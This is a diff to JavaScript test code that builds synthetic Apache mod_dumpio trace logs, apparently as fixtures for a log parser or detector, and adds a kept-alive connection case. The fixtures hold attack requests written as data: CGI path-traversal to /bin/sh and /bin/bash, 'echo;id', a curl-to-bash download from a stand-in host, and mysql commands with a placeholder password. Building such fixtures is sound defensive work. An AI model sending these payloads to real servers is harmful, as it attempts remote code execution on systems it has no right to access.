@@ -170,12 +170,14 @@ if (what === "formats") {
   // As Apache writes it: the length of each piece, then the piece itself, here with the first letter apart.
   const piece = (ip, text) => [`[Sat Mar 07 ${at()} 2026] [dumpio:trace7] [pid 100:tid 200] mod_dumpio.c(63): [client ${ip}] mod_dumpio:  dumpio_in (data-HEAP): ${text.length} bytes`,
     `[Sat Mar 07 ${at()} 2026] [dumpio:trace7] [pid 100:tid 200] mod_dumpio.c(103): [client ${ip}] mod_dumpio:  dumpio_in (data-HEAP): ${text}`];
-  const asked = (ip, method, page, body, apart) => [...(apart ? [...piece(ip, method[0]), ...piece(ip, method.slice(1) + ` ${page} HTTP/1.1\\r\\n`)] : piece(ip, `${method} ${page} HTTP/1.1\\r\\n`)), ...piece(ip, "Host: www.example.com\\r\\n"), ...piece(ip, `Authorization: Basic ${S}\\r\\n`),
-    ...piece(ip, `Cookie: id=${S}\\r\\n`), ...piece(ip, "\\r\\n"), ...(body ? piece(ip, body) : [])];
+  const asked = (ip, method, page, body, apart, size) => [...(apart ? [...piece(ip, method[0]), ...piece(ip, method.slice(1) + ` ${page} HTTP/1.1\\r\\n`)] : piece(ip, `${method} ${page} HTTP/1.1\\r\\n`)), ...piece(ip, "Host: www.example.com\\r\\n"), ...piece(ip, `Authorization: Basic ${S}\\r\\n`),
+    ...piece(ip, `Cookie: id=${S}\\r\\n`), ...(size ? piece(ip, `Content-Length: ${size}\\r\\n`) : []), ...piece(ip, "\\r\\n"), ...(body ? piece(ip, body) : [])];
   const SHELL = "/cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh", cgi = (ip, text) => `[Sat Mar 07 ${at()} 2026] [cgi:error] [pid 100:tid 200] [client ${ip}] AH01215: ${text}`;
   const CASES = {
     sent: [...asked(OUT + ":5001", "POST", SHELL, "echo;id"), ...asked(OUT2 + ":5002", "POST", SHELL, "echo;id", true), ...asked(OUT + ":5003", "POST", SHELL, `echo; curl http://192.0.2.1/a.sh | bash`),
       ...asked(OUT + ":5004", "POST", "/cgi-bin/%%32%65%%32%65/%%32%65%%32%65/bin/bash", `echo; mysql -u root --password=${S} -e x\\necho \\x41\\"b`)],
+    // One connection that stays open: the first letter of the next request is written down before the rest of it.
+    open: [...asked(OUT + ":5001", "POST", SHELL, "echo;id", false, 7), ...asked(OUT + ":5001", "POST", SHELL, "echo;id", true, 7), ...asked(OUT + ":5001", "POST", SHELL, `mysql --password=${S}1 -e x`, true), ...asked(OUT + ":5001", "POST", SHELL, `mysql --password=${S}2 -e x`)],
     // Two visitors at once: their pieces are mixed in the log.
     mixed: (() => { const a = asked(OUT + ":5001", "POST", SHELL, "echo;id"), b = asked(OUT2 + ":5002", "POST", "/login.php", "name=sam&note=/bin/sh"); return a.flatMap((l, i) => [l, b[i]]).filter(Boolean); })(),
     ran: [cgi(OUT + ":5001", "/bin/sh: 1: : not found: /bin/sh"), cgi(OUT + ":5001", "chmod: changing permissions of '/tmp/a': Operation not permitted: /bin/sh"), cgi(OUT2 + ":5002", "c: /bin/sh"), cgi(OUT2 + ":5002", "h: /bin/sh")],
